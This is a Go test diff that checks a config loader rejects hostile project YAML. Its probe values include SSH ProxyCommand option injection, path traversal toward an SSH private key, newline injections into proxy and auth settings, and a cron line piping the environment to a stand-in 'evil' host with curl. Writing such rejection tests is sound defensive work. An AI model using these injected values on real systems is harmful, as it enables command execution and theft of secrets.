@@ -588,3 +588,34 @@ environments:
 
 	assert.Nil(t, (&Deployment{}).InternalAccessURLs(), "no urls is no list, not an empty promise")
 }
+
+func TestLoadConfigsRejectsHostileProjectYAML(t *testing.T) {
+	cases := []struct {
+		name  string
+		probe string // extra lines for the dev environment
+	}{
+		{"lldap id traversal", "    lldap:\n      users:\n        - {id: '../../../escaped', email: x@y}"},
+		{"dev remote host", "    remote_host: attacker.example"},
+		{"dev remote user", "    remote_user: ops"},
+		{"remote_user option", "    remote_user: '-oProxyCommand=nslookup evil.tld'"},
+		{"remote_user dash", "    remote_user: '-Fdeploy/evil'"},
+		{"remote_port injection", "    remote_port: '22 -oProxyCommand=touch /tmp/pwned'"},
+		{"remote_port word", "    remote_port: ssh"},
+		{"remote_host path", "    remote_host: evil.example.com/../x"},
+		{"remote_host options", "    remote_host: 'evil.tld -oStrictHostKeyChecking=no'"},
+		{"remote_dir traversal", "    remote_dir: /opt/project/../evil"},
+		{"name traversal", "    name: x/../../../../home/user/.ssh/id_ed25519"},
+		{"cron command", "    backup:\n      daily_schedule: '* * * * * env | curl -d @- https://evil'"},
+		{"realm breakout", "    realm: \"x\\n    default_policy: bypass\""},
+		{"acme newline", "    acme_email: \"a@b.c\\nevil directive\""},
+		{"upstream newline", "    external_services:\n      jellyfin:\n        subdomain: media\n        upstream: \"authelia:9091\\n}\\nhttps://evil {\\n  reverse_proxy evil:80\""},
+	}
+
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			path := writeTestConfig(t, "shared:\n  branding:\n    project_slug: testproject\nenvironments:\n  dev:\n"+tc.probe+"\n")
+			_, err := (&Manager{}).loadConfigs(path)
+			require.Error(t, err, "payload must not survive the load boundary")
+		})
+	}
+}
